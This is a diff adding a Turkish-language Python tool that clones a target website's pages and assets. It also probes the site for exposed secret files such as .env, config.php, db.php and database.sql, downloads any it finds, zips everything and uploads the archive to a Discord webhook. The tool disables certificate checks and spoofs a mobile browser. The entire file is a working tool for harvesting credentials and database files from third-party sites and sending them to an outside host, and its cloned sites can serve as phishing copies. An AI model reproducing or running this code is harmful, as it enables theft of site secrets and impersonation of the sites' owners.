@@ -1,0 +1,286 @@
+import io
+import os
+import re
+import sys
+import ssl
+import time
+import zipfile
+import urllib.request
+import urllib.parse
+import urllib.error
+
+UA = ("Mozilla/5.0 (Linux; Android 12; SM-G991B) AppleWebKit/537.36 "
+      "(KHTML, like Gecko) Chrome/124.0 Mobile Safari/537.36")
+
+try:
+    CTX = ssl._create_unverified_context()
+except AttributeError:
+    CTX = None
+
+try:
+    from colorama import Fore, Style, init
+    init(autoreset=True)
+except Exception:
+    class _D(object):
+        def __getattr__(self, name):
+            return ""
+    Fore = Style = _D()
+
+def ekran_temizle():
+    try:
+        os.system("cls" if os.name == "nt" else "clear")
+    except Exception:
+        print("\n" * 40)
+
+def banner_yaz():
+    c = "{}{}".format(Fore.WHITE, Style.BRIGHT)
+    c += "\n   ____                      "
+    c += "\n  / ___|___  _ __  _   _     "
+    c += "\n | |   / _ \\| '_ \\| | | |    "
+    c += "\n | |__| (_) | |_) | |_| |    "
+    c += "\n  \\____\\___/| .__/ \\__, |    "
+    c += "\n            |_|    |___/     "
+    c += "{}".format(Style.RESET_ALL)
+    print(c + "\n")
+    print("  {}Kurucu - Mamistadev{}".format(Fore.WHITE, Style.RESET_ALL))
+    print("  {}Site Kopyalama Tools /Pazarhane{}".format(Fore.WHITE, Style.RESET_ALL))
+    print()
+
+def get(url, timeout=20):
+    req = urllib.request.Request(url, headers={"User-Agent": UA, "Accept": "*/*"})
+    if CTX is not None:
+        r = urllib.request.urlopen(req, timeout=timeout, context=CTX)
+    else:
+        r = urllib.request.urlopen(req, timeout=timeout)
+    try:
+        final = r.geturl()
+        body = r.read()
+        headers = dict(r.headers.items())
+    finally:
+        r.close()
+    return final, body, headers
+
+def safe_name(url):
+    p = urllib.parse.urlparse(url).path.strip("/")
+    if not p or p.endswith("/"):
+        p += "index.html"
+    p = p.replace("/", "_")
+    if len(p) > 120:
+        p = p[:120]
+    return p or "index.html"
+
+def kopyala(url, wh):
+    base_host = urllib.parse.urlparse(url).hostname or "site"
+    base_root = "https://" + base_host
+
+    print("  {}[*] Hedef Site Kopyalanıyor...{}".format(Fore.WHITE, Style.RESET_ALL))
+    print("  {}[*] URL: {}{}".format(Fore.WHITE, url, Style.RESET_ALL))
+    print()
+
+    try:
+        final, body, headers = get(url)
+    except Exception as e:
+        print("  {}[!] Site açılamadı: {}: {}{}".format(
+            Fore.WHITE, type(e).__name__, e, Style.RESET_ALL))
+        return
+
+    try:
+        html = body.decode("utf-8", "replace")
+    except Exception:
+        html = ""
+
+    print("  {}[+] Ana sayfa: {} B{}".format(Fore.WHITE, len(body), Style.RESET_ALL))
+
+    assets = {}
+
+    patterns = [
+        r'<script[^>]*src=["\']([^"\']+)["\']',
+        r'<link[^>]*href=["\']([^"\']+\.css[^"\']*)["\']',
+        r'<img[^>]*src=["\']([^"\']+)["\']',
+        r'<link[^>]*href=["\']([^"\']+\.(?:woff2?|ttf|otf))["\']',
+        r'<(?:source|video|audio)[^>]*src=["\']([^"\']+)["\']',
+    ]
+
+    to_fetch = set()
+    for pat in patterns:
+        for m in re.finditer(pat, html, re.I):
+            u = m.group(1).strip()
+            if u.startswith(("data:", "#", "javascript:", "mailto:", "tel:")):
+                continue
+            abs_u = urllib.parse.urljoin(final, u)
+            try:
+                if urllib.parse.urlparse(abs_u).hostname == base_host:
+                    to_fetch.add(abs_u)
+            except Exception:
+                pass
+
+    pages = set()
+    for m in re.finditer(r'<a[^>]*href=["\']([^"\']+)["\']', html, re.I):
+        u = m.group(1).strip()
+        if u.startswith(("#", "javascript:", "mailto:", "tel:")):
+            continue
+        abs_u = urllib.parse.urljoin(final, u)
+        try:
+            if urllib.parse.urlparse(abs_u).hostname == base_host:
+                pages.add(abs_u)
+        except Exception:
+            pass
+
+    pages = list(pages)
+    if len(pages) > 80:
+        pages = pages[:80]
+
+    print("  {}[+] {} asset, {} iç sayfa{}".format(
+        Fore.WHITE, len(to_fetch), len(pages), Style.RESET_ALL))
+
+    print()
+    print("  {}[*] Kaynak kod dosyaları deneniyor...{}".format(Fore.WHITE, Style.RESET_ALL))
+
+    code_paths = [
+        "index.php", "index.py", "config.php", "config.py", "db.php",
+        ".env", "app.py", "main.py", "server.py", "database.sql",
+        "composer.json", "package.json", "requirements.txt",
+    ]
+    code_hits = 0
+    for path in code_paths:
+        test_url = base_root + "/" + path
+        try:
+            req = urllib.request.Request(test_url, method="HEAD", headers={"User-Agent": UA})
+            if CTX is not None:
+                r = urllib.request.urlopen(req, timeout=5, context=CTX)
+            else:
+                r = urllib.request.urlopen(req, timeout=5)
+            status = r.getcode()
+            r.close()
+            if status == 200:
+                to_fetch.add(test_url)
+                code_hits += 1
+                print("    {}[!] Açık: {}{}".format(Fore.WHITE, path, Style.RESET_ALL))
+        except Exception:
+            pass
+
+    if code_hits == 0:
+        print("    {}(Sunucu kaynak kodları gizliyor){}".format(Fore.WHITE, Style.RESET_ALL))
+    print()
+
+    done = 0
+    total = len(to_fetch) + len(pages)
+    for u in sorted(to_fetch):
+        try:
+            fu, b, h = get(u, timeout=15)
+            if b[:100].lower().find(b"<html") >= 0 and len(b) < 5000:
+                done += 1
+                continue
+            name = safe_name(fu)
+            assets[name] = b
+            done += 1
+            sys.stdout.write("\r  {}[*] İndiriliyor: {}/{}{}".format(
+                Fore.WHITE, done, total, Style.RESET_ALL))
+            sys.stdout.flush()
+        except Exception:
+            done += 1
+    print()
+
+    for u in pages:
+        try:
+            fu, b, h = get(u, timeout=15)
+            name = safe_name(fu)
+            if not name.endswith(".html"):
+                name += ".html"
+            assets[name] = b
+        except Exception:
+            pass
+
+    buf = io.BytesIO()
+    try:
+        zf = zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED)
+    except Exception:
+        zf = zipfile.ZipFile(buf, "w")
+    try:
+        zf.writestr("index.html", body)
+        for n, b in assets.items():
+            zf.writestr(n, b)
+        try:
+            zf.writestr("README.txt",
+                        "Site  : {}\nHost  : {}\nAlındı : {}\nDosya : {} adet\n".format(
+                            url, base_host,
+                            time.strftime("%Y-%m-%d %H:%M:%S"),
+                            len(assets) + 1))
+        except Exception:
+            pass
+    finally:
+        zf.close()
+
+    zip_bytes = buf.getvalue()
+    print()
+    print("  {}[+] Zip: {} B, {} dosya{}".format(
+        Fore.WHITE, len(zip_bytes), len(assets) + 1, Style.RESET_ALL))
+
+    fname = base_host.replace(".", "_") + ".zip"
+    boundary = "----ciph" + str(int(time.time() * 1000000))
+
+    mp = ("--{}\r\nContent-Disposition: form-data; "
+          "name=\"file\"; filename=\"{}\"\r\n"
+          "Content-Type: application/zip\r\n\r\n").format(boundary, fname)
+    mp = mp.encode("utf-8")
+    mp += zip_bytes + b"\r\n"
+    mp += ("--{}--\r\n".format(boundary)).encode("utf-8")
+
+    req = urllib.request.Request(wh, data=mp, method="POST", headers={
+        "Content-Type": "multipart/form-data; boundary=" + boundary,
+        "User-Agent": UA,
+    })
+    try:
+        if CTX is not None:
+            r = urllib.request.urlopen(req, timeout=120, context=CTX)
+        else:
+            r = urllib.request.urlopen(req, timeout=120)
+        status = r.getcode()
+        r.close()
+        print("  {}[✔] Webhook: {} -> {}{}".format(
+            Fore.WHITE, fname, status, Style.RESET_ALL))
+    except urllib.error.HTTPError as e:
+        print("  {}[!] Webhook HTTP {}: {}{}".format(
+            Fore.WHITE, e.code, str(e.reason), Style.RESET_ALL))
+    except Exception as e:
+        print("  {}[!] Webhook hatası: {}{}".format(
+            Fore.WHITE, e, Style.RESET_ALL))
+
+def ana_menu():
+    while True:
+        ekran_temizle()
+        banner_yaz()
+
+        while True:
+            url = input("  {}URL: {}".format(Fore.WHITE, Style.RESET_ALL)).strip()
+            if not url:
+                print("  {}[!] HATA: URL boş olamaz.{}\n".format(
+                    Fore.WHITE, Style.RESET_ALL))
+                continue
+            if not url.startswith(("http://", "https://")):
+                url = "https://" + url
+            break
+
+        print()
+        while True:
+            wh = input("  {}Webhook: {}".format(Fore.WHITE, Style.RESET_ALL)).strip()
+            if not wh:
+                print("  {}[!] HATA: Webhook boş olamaz.{}\n".format(
+                    Fore.WHITE, Style.RESET_ALL))
+                continue
+            if "discord.com/api/webhooks/" not in wh:
+                print("  {}[!] HATA: Discord webhook değil.{}\n".format(
+                    Fore.WHITE, Style.RESET_ALL))
+                continue
+            break
+
+        print()
+        kopyala(url, wh)
+        print()
+        input("  {}Devam için Enter…{}".format(Fore.WHITE, Style.RESET_ALL))
+
+if __name__ == "__main__":
+    try:
+        ana_menu()
+    except KeyboardInterrupt:
+        print("\n  {}[*] Durduruldu.{}".format(Fore.WHITE, Style.RESET_ALL))
